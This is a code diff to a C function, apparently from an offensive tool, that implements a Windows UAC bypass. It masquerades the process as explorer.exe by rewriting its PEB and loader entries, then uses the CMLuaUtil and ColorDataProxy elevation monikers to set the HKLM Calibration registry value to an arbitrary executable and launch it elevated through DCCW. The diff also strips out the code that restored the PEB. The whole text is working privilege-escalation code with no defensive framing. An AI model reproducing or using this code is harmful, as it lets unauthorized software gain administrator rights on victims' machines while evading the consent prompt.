@@ -4,7 +4,8 @@
 #include "winapi_loader.h"
 #include <unknwn.h>
 
-STRINGW(explorer, "\\explorer.exe")
+STRINGW(explorer, "explorer")
+STRINGW(explorer_exe, "explorer.exe")
 STRINGW(cmmoniker, "Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}")
 STRINGW(cuimoniker, "Elevation:Administrator!new:{D2E7041B-2927-42fb-8E9F-7CE93B6DC937}")
 STRINGW(regpath, "Software\\Microsoft\\Windows NT\\CurrentVersion\\ICM\\Calibration")
@@ -67,20 +68,24 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     while (windir_val[windir_val_len] != L'\0') windir_val_len++;
 
     int explorer_len = 0;
-    while (explorer[explorer_len] != L'\0') explorer_len++;
+    while (explorer_exe[explorer_len] != L'\0') explorer_len++;
 
-    int chExpl_count = windir_val_len + explorer_len + 1;
+    int chExpl_count = windir_val_len + 1 + explorer_len + 1;
     WCHAR chExpl[chExpl_count];
 
     int len = 0;
     for (int i = 0; i < windir_val_len; i++) {
-        chExpl[len++] = windir_val[i];
+        WCHAR c = windir_val[i];
+        if (i > 1 && c >= L'A' && c <= L'Z') c += 0x20;
+        chExpl[len++] = c;
     }
-	
+
+    chExpl[len++] = L'\\';
+
     for (int j = 0; j < explorer_len; j++) {
-        chExpl[len++] = explorer[j];
+        chExpl[len++] = explorer_exe[j];
     }
-    chExpl[len] = L'\0'; 
+    chExpl[len] = L'\0';
 
     PPEB peb = (void*)__readgsqword(0x60);
 
@@ -94,14 +99,8 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     }
     wExe[pLen] = L'\0';
 
-    UNICODE_STRING origImagePath = peb->ProcessParameters->ImagePathName;
-    UNICODE_STRING origCommandLine = peb->ProcessParameters->CommandLine;
-    PLDR_DATA_TABLE_ENTRY pSpoofed = NULL;
-    UNICODE_STRING origFullDllName = {0};
-    UNICODE_STRING origBaseDllName = {0};
-
     InitUnicodeString(&peb->ProcessParameters->ImagePathName, chExpl);
-    InitUnicodeString(&peb->ProcessParameters->CommandLine, chExpl);
+    InitUnicodeString(&peb->ProcessParameters->CommandLine, explorer);
 
     PLIST_ENTRY pStart = (PLIST_ENTRY)peb->Ldr->Reserved2[1]; 
 
@@ -122,12 +121,9 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
             }
 
             if (s1[i] == L'\0' && s2[i] == L'\0') {
-                pSpoofed = pEntry;
-                origFullDllName = pEntry->FullDllName;
-                UNICODE_STRING* pBase = (UNICODE_STRING*)&pEntry->Reserved4[0];
-                origBaseDllName = *pBase;
                 InitUnicodeString(&pEntry->FullDllName, chExpl);
-                InitUnicodeString(pBase, explorer);
+                UNICODE_STRING* pBase = (UNICODE_STRING*)&pEntry->Reserved4[0];
+                InitUnicodeString(pBase, explorer_exe);
             }
         }
         pCurr = pCurr->Flink;
@@ -176,20 +172,8 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     pMoniker->lpVtbl->Release(pMoniker);
     pBindCtx->lpVtbl->Release(pBindCtx);
     
-    if (FAILED(hrObj)) {
-        peb->ProcessParameters->ImagePathName = origImagePath;
-        peb->ProcessParameters->CommandLine = origCommandLine;
-
-        if (pSpoofed) {
-            pSpoofed->FullDllName = origFullDllName;
-            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
-            *pBase = origBaseDllName;
-        }
-
-        CoUninitialize();
-
+    if (FAILED(hrObj))
         return FALSE;
-    }
     
     IBindCtx* pBindCtx2 = NULL;
     IMoniker* pMoniker2 = NULL;
@@ -215,52 +199,19 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     pMoniker2->lpVtbl->Release(pMoniker2);
     pBindCtx2->lpVtbl->Release(pBindCtx2);
     
-    if (FAILED(hrObj2)) {
-        peb->ProcessParameters->ImagePathName = origImagePath;
-        peb->ProcessParameters->CommandLine = origCommandLine;
-
-        if (pSpoofed) {
-            pSpoofed->FullDllName = origFullDllName;
-            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
-            *pBase = origBaseDllName;
-        }
-
-        CoUninitialize();
-
+    if (FAILED(hrObj2))
         return FALSE;
-    }
 
     HRESULT hrReg = CMLuaUtil->lpVtbl->SetRegistryStringValue(CMLuaUtil, HKEY_LOCAL_MACHINE, regpath, calibrator, exePath);
 
-    if (FAILED(hrReg)) {
-        peb->ProcessParameters->ImagePathName = origImagePath;
-        peb->ProcessParameters->CommandLine = origCommandLine;
-
-        if (pSpoofed) {
-            pSpoofed->FullDllName = origFullDllName;
-            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
-            *pBase = origBaseDllName;
-        }
-
-        CoUninitialize();
-
+    if (FAILED(hrReg))
         return false;
-    }
 
     HRESULT hrColor = ColorDataProxy->lpVtbl->LaunchDccw(ColorDataProxy, 0);
     ColorDataProxy->lpVtbl->Release(ColorDataProxy);
 
     CMLuaUtil->lpVtbl->SetRegistryStringValue(CMLuaUtil, HKEY_LOCAL_MACHINE, regpath, calibrator, original); // Cleanup
     CMLuaUtil->lpVtbl->Release(CMLuaUtil);
-
-    peb->ProcessParameters->ImagePathName = origImagePath;
-    peb->ProcessParameters->CommandLine = origCommandLine;
-
-    if (pSpoofed) {
-        pSpoofed->FullDllName = origFullDllName;
-        UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
-        *pBase = origBaseDllName;
-    }
 
     CoUninitialize();
 
